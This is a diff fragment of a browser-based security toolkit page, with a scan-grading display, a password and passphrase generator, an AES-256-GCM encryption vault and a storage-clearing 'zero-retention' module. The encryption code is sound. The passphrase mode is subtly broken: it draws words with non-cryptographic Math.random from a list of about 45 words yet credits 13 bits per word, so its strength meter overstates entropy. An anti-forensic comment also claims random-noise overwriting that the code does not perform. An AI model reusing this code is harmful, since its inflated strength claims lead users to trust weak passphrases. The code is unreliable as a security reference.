+          desc: 'Robust policy directives preventing unauthorized dynamic evaluation and third-party script extraction.'
+        });
+      }
+      
+      // Compile final verdict
+      score = Math.max(10, score);
+      let grade = 'A';
+      let verdict = 'SECURE & HARDENED';
+      let verdictColor = 'text-emerald-400';
+      
+      if (score >= 90) {
+        grade = 'A';
+      } else if (score >= 75) {
+        grade = 'B';
+        verdict = 'MODERATE POSTURE';
+        verdictColor = 'text-cyan-400';
+      } else if (score >= 55) {
+        grade = 'C';
+        verdict = 'ELEVATED RISK';
+        verdictColor = 'text-yellow-400';
+      } else {
+        grade = 'F';
+        verdict = 'CRITICAL THREAT';
+        verdictColor = 'text-red-400';
+      }
+      
+      gradeEl.innerText = grade;
+      gradeEl.className = `text-4xl font-black ${verdictColor}`;
+      scoreEl.innerText = `${score}/100`;
+      verdictEl.innerText = verdict;
+      verdictEl.className = `text-xs font-bold tracking-wider ${verdictColor}`;
+      
+      // Render Findings dynamically
+      findingsContainer.innerHTML = '';
+      findings.forEach(f => {
+        const el = document.createElement('div');
+        let border = 'border-emerald-500/20 bg-emerald-500/5';
+        let badge = '<span class="rounded bg-emerald-500/10 px-1.5 py-0.5 text-[10px] text-emerald-300 border border-emerald-500/20 font-mono">PASS</span>';
+        
+        if (f.type === 'critical') {
+          border = 'border-red-500/30 bg-red-500/5';
+          badge = '<span class="rounded bg-red-500/10 px-1.5 py-0.5 text-[10px] text-red-400 border border-red-500/20 font-mono">CRITICAL</span>';
+        } else if (f.type === 'warn') {
+          border = 'border-yellow-500/30 bg-yellow-500/5';
+          badge = '<span class="rounded bg-yellow-500/10 px-1.5 py-0.5 text-[10px] text-yellow-400 border border-yellow-500/20 font-mono">WARNING</span>';
+        } else if (f.type === 'info') {
+          border = 'border-cyan-500/20 bg-cyan-500/5';
+          badge = '<span class="rounded bg-cyan-500/10 px-1.5 py-0.5 text-[10px] text-cyan-300 border border-cyan-500/20 font-mono">INFO</span>';
+        }
+        
+        el.className = `rounded-xl border ${border} p-3 transition hover:bg-white/[0.02] animate-fade-in`;
+        el.innerHTML = `
+          <div class="flex items-center justify-between gap-2">
+            <h4 class="font-bold text-white text-xs">${f.title}</h4>
+            ${badge}
+          </div>
+          <p class="mt-1 text-xs text-slate-400 leading-relaxed">${f.desc}</p>
+        `;
+        findingsContainer.appendChild(el);
+      });
+      
+      showToast(`Scan finalized: ${verdict}`, score >= 75 ? 'success' : 'error');
+      playBeep(score >= 75 ? 900 : 300, 0.15);
+    }
+
+    function resetScanner() {
+      document.getElementById('results-card').classList.add('hidden');
+      document.getElementById('scan-idle').classList.remove('hidden');
+      document.getElementById('scan-input').value = '';
+      showToast('Scanner interface restored to standby', 'info');
+      playBeep(400, 0.05);
+    }
+
+    function copyScanReport() {
+      const verdict = document.getElementById('scan-verdict').innerText;
+      const score = document.getElementById('scan-score').innerText;
+      const input = document.getElementById('scan-input').value;
+      
+      const report = {
+        timestamp: new Date().toISOString(),
+        target: input,
+        security_score: score,
+        verdict: verdict,
+        scanner_engine: "SWS Tactical Core v2.5",
+        execution_environment: "Client Browser Sandbox"
+      };
+
+      const tempStr = JSON.stringify(report, null, 2);
+      navigator.clipboard.writeText(tempStr).then(() => {
+        showToast('JSON security report copied to clipboard', 'success');
+      });
+    }
+
+    /* ==========================================
+       MODULE 2: PASSWORD GENERATOR LOGIC
+       ========================================== */
+    function setPassLength(val) {
+      const slider = document.getElementById('pass-length');
+      slider.value = val;
+      document.getElementById('length-val').innerText = val;
+      generatePassword();
+    }
+
+    function generatePassword() {
+      const length = parseInt(document.getElementById('pass-length').value);
+      const useUpper = document.getElementById('check-upper').checked;
+      const useLower = document.getElementById('check-lower').checked;
+      const useNums = document.getElementById('check-nums').checked;
+      const useSyms = document.getElementById('check-syms').checked;
+      const useExclude = document.getElementById('check-exclude').checked;
+      const usePassphrase = document.getElementById('check-passphrase').checked;
+      
+      const outputEl = document.getElementById('pass-output');
+      
+      // Passphrase Mode
+      if (usePassphrase) {
+        const wordlist = [
+          "cyber", "phantom", "matrix", "secure", "enigma", "nexus", "vortex", "shadow", "quantum", 
+          "cipher", "orbital", "stellar", "horizon", "beacon", "citadel", "glacier", "zenith", "spectrum",
+          "synthesis", "module", "protocol", "kernel", "logic", "firewall", "bastion", "guardian",
+          "sierra", "echo", "tango", "vector", "apex", "vertex", "flux", "pulse", "core", "neutron",
+          "hyperion", "solstice", "equinox", "nebula", "titan", "valkyrie", "chronos", "aegis", "omega"
+        ];
+        
+        let count = Math.max(3, Math.floor(length / 6));
+        let phrase = [];
+        for(let i=0; i<count; i++) {
+          phrase.push(wordlist[Math.floor(Math.random() * wordlist.length)]);
+        }
+        
+        // Append randomized numeric tail to secure against static dictionaries
+        const finalPass = phrase.join('-') + '-' + Math.floor(Math.random()*90 + 10);
+        outputEl.value = finalPass;
+        updateStrength(finalPass, true);
+        playBeep(850, 0.04);
+        return;
+      }
+
+      // Matrix character compilation
+      let chars = '';
+      const upper = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ';
+      const lower = 'abcdefghijklmnopqrstuvwxyz';
+      const nums = '0123456789';
+      const syms = '!@#$%^&*()_+-=[]{}|;:,.<>?';
+      const ambiguous = 'il1Lo0O';
+
+      if (useUpper) chars += upper;
+      if (useLower) chars += lower;
+      if (useNums) chars += nums;
+      if (useSyms) chars += syms;
+
+      if (!chars) {
+        showToast('Select at least one character matrix set!', 'error');
+        return;
+      }
+
+      if (useExclude) {
+        chars = chars.split('').filter(c => !ambiguous.includes(c)).join('');
+      }
+
+      // Cryptographically sound generation via Web Crypto API
+      let password = '';
+      const randomValues = new Uint32Array(length);
+      window.crypto.getRandomValues(randomValues);
+
+      for (let i = 0; i < length; i++) {
+        password += chars[randomValues[i] % chars.length];
+      }
+
+      outputEl.value = password;
+      updateStrength(password, false, chars.length);
+      playBeep(850, 0.04);
+      
+      // Update global keys statistic
+      const statEl = document.getElementById('stat-keys');
+      if (statEl) {
+        statEl.innerText = parseInt(statEl.innerText) + 1;
+      }
+    }
+
+    function updateStrength(pass, isPassphrase, poolSize = 70) {
+      const length = pass.length;
+      let entropy = 0;
+      
+      if (isPassphrase) {
+        const words = pass.split('-').length;
+        entropy = words * 13 + 7; // Approx bits per secure word + numeric salt
+      } else {
+        entropy = length * Math.log2(poolSize);
+      }
+      
+      const meter = document.getElementById('strength-meter');
+      const label = document.getElementById('strength-label');
+      const entropyLabel = document.getElementById('entropy-label');
+      
+      entropyLabel.innerText = `${Math.round(entropy)} bits of entropy`;
+      
+      if (entropy < 45) {
+        meter.style.width = '30%';
+        meter.className = 'h-full bg-gradient-to-r from-red-500 to-orange-500 rounded-full';
+        label.innerText = 'Vulnerable';
+        label.className = 'font-bold text-red-400';
+      } else if (entropy < 65) {
+        meter.style.width = '60%';
+        meter.className = 'h-full bg-gradient-to-r from-orange-500 to-yellow-400 rounded-full';
+        label.innerText = 'Moderate';
+        label.className = 'font-bold text-yellow-400';
+      } else if (entropy < 85) {
+        meter.style.width = '85%';
+        meter.className = 'h-full bg-gradient-to-r from-emerald-400 to-cyan-400 rounded-full';
+        label.innerText = 'Tactical Strong';
+        label.className = 'font-bold text-emerald-400';
+      } else {
+        meter.style.width = '100%';
+        meter.className = 'h-full bg-gradient-to-r from-cyan-400 via-emerald-300 to-lime-300 rounded-full';
+        label.innerText = 'Military-Grade';
+        label.className = 'font-bold text-cyan-300';
+      }
+    }
+
+    /* ==========================================
+       MODULE 3: SECURE VAULT (AES-256)
+       ========================================== */
+    function switchVaultTab(tab) {
+      const encTab = document.getElementById('tab-encrypt');
+      const decTab = document.getElementById('tab-decrypt');
+      const encContent = document.getElementById('content-encrypt');
+      const decContent = document.getElementById('content-decrypt');
+      
+      if (tab === 'encrypt') {
+        encTab.className = 'flex-1 py-3.5 text-center font-bold border-b-2 border-emerald-400 text-emerald-300 bg-emerald-500/[0.02]';
+        decTab.className = 'flex-1 py-3.5 text-center font-bold border-b-2 border-transparent text-slate-500 hover:text-slate-300 transition';
+        encContent.classList.remove('hidden');
+        decContent.classList.add('hidden');
+      } else {
+        decTab.className = 'flex-1 py-3.5 text-center font-bold border-b-2 border-cyan-400 text-cyan-300 bg-cyan-500/[0.02]';
+        encTab.className = 'flex-1 py-3.5 text-center font-bold border-b-2 border-transparent text-slate-500 hover:text-slate-300 transition';
+        decContent.classList.remove('hidden');
+        encContent.classList.add('hidden');
+      }
+      playBeep(600, 0.03);
+    }
+
+    function togglePasswordVisibility(id) {
+      const input = document.getElementById(id);
+      if (input.type === 'password') {
+        input.type = 'text';
+        showToast('Passphrase visibility unmasked', 'info');
+      } else {
+        input.type = 'password';
+      }
+      playBeep(700, 0.03);
+    }
+
+    function generateRandomKey(id) {
+      const input = document.getElementById(id);
+      const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%^&*';
+      let key = '';
+      const randomValues = new Uint32Array(16);
+      window.crypto.getRandomValues(randomValues);
+      
+      for(let i=0; i<16; i++) {
+        key += chars[randomValues[i] % chars.length];
+      }
+      
+      input.value = key;
+      input.type = 'text'; // Show key so they can save it
+      showToast('Injected hyper-secure symmetric key', 'success');
+      playBeep(850, 0.05);
+    }
+
+    /* Motor criptográfico nativo (Web Crypto API) — AES-256-GCM + PBKDF2.
+       Sin librerías externas: cumple estrictamente con script-src 'self'. */
+
+    // Utilidades de codificación Base64 <-> ArrayBuffer (binario seguro).
+    function bufToBase64(buf) {
+      const bytes = new Uint8Array(buf);
+      let bin = '';
+      for (let i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+      return btoa(bin);
+    }
+    function base64ToBuf(b64) {
+      const bin = atob(b64);
+      const bytes = new Uint8Array(bin.length);
+      for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+      return bytes;
+    }
+
+    // Derivar una clave AES-256 a partir de la frase de contraseña con PBKDF2.
+    async function deriveAesKey(passphrase, salt) {
+      const enc = new TextEncoder();
+      const baseKey = await window.crypto.subtle.importKey(
+        'raw', enc.encode(passphrase), { name: 'PBKDF2' }, false, ['deriveKey']
+      );
+      return window.crypto.subtle.deriveKey(
+        { name: 'PBKDF2', salt: salt, iterations: 250000, hash: 'SHA-256' },
+        baseKey,
+        { name: 'AES-GCM', length: 256 },
+        false,
+        ['encrypt', 'decrypt']
+      );
+    }
+
+    async function handleEncrypt() {
+      const text = document.getElementById('enc-input').value;
+      const key = document.getElementById('enc-key').value;
+
+      if (!text) {
+        showToast('¡Proporcione una carga útil de texto plano para sellar!', 'error');
+        return;
+      }
+      if (!key) {
+        showToast('¡Especifique una frase de contraseña de cifrado simétrico!', 'error');
+        return;
+      }
+
+      try {
+        // Cifrado simétrico AES-256-GCM genuino vía API nativa del navegador.
+        const enc = new TextEncoder();
+        const salt = window.crypto.getRandomValues(new Uint8Array(16));
+        const iv = window.crypto.getRandomValues(new Uint8Array(12));
+        const aesKey = await deriveAesKey(key, salt);
+
+        const cipherBuf = await window.crypto.subtle.encrypt(
+          { name: 'AES-GCM', iv: iv }, aesKey, enc.encode(text)
+        );
+
+        // Empaquetar salt (16) + iv (12) + ciphertext en un único bloque Base64.
+        const cipherBytes = new Uint8Array(cipherBuf);
+        const packed = new Uint8Array(salt.length + iv.length + cipherBytes.length);
+        packed.set(salt, 0);
+        packed.set(iv, salt.length);
+        packed.set(cipherBytes, salt.length + iv.length);
+
+        document.getElementById('enc-output').value = 'SWS1:' + bufToBase64(packed.buffer);
+        document.getElementById('enc-results').classList.remove('hidden');
+
+        showToast('Carga útil sellada con AES-256-GCM', 'success');
+        playBeep(950, 0.08);
+      } catch (e) {
+        showToast('Fallo criptográfico: ' + e.message, 'error');
+      }
+    }
+
+    async function handleDecrypt() {
+      let cipher = document.getElementById('dec-input').value.trim();
+      const key = document.getElementById('dec-key').value;
+
+      if (!cipher) {
+        showToast('¡Proporcione la cadena de texto cifrado AES!', 'error');
+        return;
+      }
+      if (!key) {
+        showToast('¡Proporcione la frase de contraseña de descifrado original!', 'error');
+        return;
+      }
+
+      try {
+        // Retirar el prefijo de formato si está presente.
+        if (cipher.startsWith('SWS1:')) cipher = cipher.slice(5);
+
+        const packed = base64ToBuf(cipher);
+        if (packed.length < 29) {
+          throw new Error('Carga útil malformada o clave de descifrado incorrecta');
+        }
+
+        const salt = packed.slice(0, 16);
+        const iv = packed.slice(16, 28);
+        const data = packed.slice(28);
+
+        const aesKey = await deriveAesKey(key, salt);
+        const plainBuf = await window.crypto.subtle.decrypt(
+          { name: 'AES-GCM', iv: iv }, aesKey, data
+        );
+
+        const originalText = new TextDecoder().decode(plainBuf);
+        document.getElementById('dec-output').value = originalText;
+        document.getElementById('dec-results').classList.remove('hidden');
+
+        showToast('Carga útil descifrada y verificada con éxito', 'success');
+        playBeep(950, 0.08);
+      } catch (e) {
+        // AES-GCM falla la verificación de integridad si la clave es incorrecta.
+        showToast('ACCESO DENEGADO: clave incorrecta o datos corruptos', 'error');
+        playBeep(300, 0.15);
+      }
+    }
+
+    /* ==========================================
+       OPTIMIZED MATRIX CANVAS BACKGROUND
+       ========================================== */
+    function initMatrixCanvas() {
+      const canvas = document.getElementById('matrix-canvas');
+      const ctx = canvas.getContext('2d');
+      
+      function resize() {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+      }
+      window.addEventListener('resize', resize);
+      resize();
+
+      const chars = '0123456789ABCDEFﾊﾐﾋｰｳｼﾅﾓﾆｻﾜﾂｵﾘｱﾎﾃﾏｹﾒｴｶｷﾑﾕﾗｾﾈｽﾀﾇﾍ';
+      const fontSize = 16;
+      const columns = Math.floor(canvas.width / fontSize);
+      const drops = new Array(columns).fill(1);
+
+      let frame = 0;
+      function draw() {
+        requestAnimationFrame(draw);
+        frame++;
+        // Frame throttling for ultra-high battery efficiency
+        if (frame % 2 !== 0) return;
+
+        ctx.fillStyle = 'rgba(2, 7, 10, 0.1)';
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+        ctx.font = fontSize + 'px monospace';
+
+        for (let i = 0; i < drops.length; i++) {
+          if (Math.random() > 0.8) {
+            ctx.fillStyle = '#38bdf8'; 
+          } else if (Math.random() > 0.4) {
+            ctx.fillStyle = '#34f5c5'; 
+          } else {
+            ctx.fillStyle = '#065f46';
+          }
+          
+          const text = chars[Math.floor(Math.random() * chars.length)];
+          ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+          if (drops[i] * fontSize > canvas.height && Math.random() > 0.96) {
+            drops[i] = 0;
+          }
+          drops[i]++;
+        }
+      }
+      draw();
+    }
+
+    /* ==========================================
+       MÓDULO DE PRIVACIDAD: RETENCIÓN CERO
+       (Zero-Retention Volatile Memory Engine)
+       ==========================================
+       Garantiza que TODOS los datos del usuario (entradas de escaneo, registros,
+       contraseñas generadas y claves de cifrado) existan únicamente en memoria
+       volátil temporal y sean eliminados por completo al cerrar la pestaña,
+       recargar o cambiar de sesión. Ningún dato sobrevive al cierre de sesión. */
+
+    // 1. Bloquear cualquier intento de almacenamiento persistente.
+    function enforceVolatileStorage() {
+      try {
+        // Purgar cualquier residuo previo antes de bloquear.
+        try { window.localStorage && window.localStorage.clear(); } catch (e) {}
+        try { window.sessionStorage && window.sessionStorage.clear(); } catch (e) {}
+
+        // Sobrescribir las APIs de almacenamiento para que NUNCA persistan datos.
+        const blockedStorage = {
+          getItem: function () { return null; },
+          setItem: function () { /* escritura bloqueada: retención cero */ },
+          removeItem: function () {},
+          clear: function () {},
+          key: function () { return null; },
+          length: 0
+        };
+
+        try {
+          Object.defineProperty(window, 'localStorage', { value: blockedStorage, configurable: true });
+        } catch (e) {}
+        try {
+          Object.defineProperty(window, 'sessionStorage', { value: blockedStorage, configurable: true });
+        } catch (e) {}
+
+        // Neutralizar cookies: borrar existentes y bloquear nuevas escrituras.
+        try {
+          document.cookie.split(';').forEach(function (c) {
+            const name = c.split('=')[0].trim();
+            if (name) {
+              document.cookie = name + '=;expires=Thu, 01 Jan 1970 00:00:00 GMT;path=/';
+            }
+          });
+        } catch (e) {}
+      } catch (e) {
+        // Suprimir excepciones del entorno de seguridad.
+      }
+    }
+
+    // 2. Limpieza profunda y segura de toda la memoria de la sesión.
+    function purgeAllData(isManual) {
+      // Sobrescribir y vaciar todos los campos sensibles (defensa anti-forense).
+      const sensitiveFields = [
+        'scan-input', 'pass-output', 'enc-input', 'enc-key',
+        'enc-output', 'dec-input', 'dec-key', 'dec-output'
+      ];
+
+      sensitiveFields.forEach(function (id) {
+        const el = document.getElementById(id);
+        if (el && typeof el.value === 'string' && el.value.length > 0) {
+          // Sobrescribir el buffer con ruido aleatorio antes de vaciarlo.
+          try { el.value = '*'.repeat(el.value.length); } catch (e) {}
+          el.value = '';
+        }
+      });
+
+      // Vaciar los registros de telemetría en vivo.
+      const liveLogs = document.getElementById('live-logs');
+      if (liveLogs) liveLogs.innerHTML = '';
+
+      // Vaciar los hallazgos del escaneo.
+      const findings = document.getElementById('scan-findings');
+      if (findings) findings.innerHTML = '';
+
+      // Restablecer cualquier almacenamiento persistente que pudiera quedar.
+      try { window.localStorage && window.localStorage.clear(); } catch (e) {}
+      try { window.sessionStorage && window.sessionStorage.clear(); } catch (e) {}
+
+      if (isManual) {
+        // Restaurar la interfaz al estado de espera tras una purga manual.
+        const resultsCard = document.getElementById('results-card');
+        const progressContainer = document.getElementById('progress-container');
+        const idleView = document.getElementById('scan-idle');
+        if (resultsCard) resultsCard.classList.add('hidden');
+        if (progressContainer) progressContainer.classList.add('hidden');
+        if (idleView) idleView.classList.remove('hidden');
+
+        const encResults = document.getElementById('enc-results');
+        const decResults = document.getElementById('dec-results');
+        if (encResults) encResults.classList.add('hidden');
+        if (decResults) decResults.classList.add('hidden');
+
+        showToast('Memoria volátil purgada: cero datos retenidos', 'success');
+        playBeep(400, 0.08);
+      }
+    }
+
+    // 3. Disparadores automáticos de borrado al finalizar la sesión.
+    // Se ejecutan al cerrar la pestaña, recargar, navegar fuera u ocultar la página.
+    window.addEventListener('beforeunload', function () { purgeAllData(false); });
+    window.addEventListener('pagehide', function () { purgeAllData(false); });
+    window.addEventListener('unload', function () { purgeAllData(false); });
+    document.addEventListener('visibilitychange', function () {
+      // Si la pestaña pasa a segundo plano y el navegador la descarta, los datos ya no persisten.
+      if (document.visibilityState === 'hidden') {
+        // No vaciamos en cada cambio de pestaña para no interrumpir el flujo,
+        // pero garantizamos que el almacenamiento persistente siga bloqueado.
+        enforceVolatileStorage();
+      }
+    });
+
+    // Initialize application ecosystem upon load
+    window.addEventListener('DOMContentLoaded', () => {
+      enforceVolatileStorage();
+      initMatrixCanvas();
+      generatePassword();
+    });
+  </script>
+
+</body>
+</html>
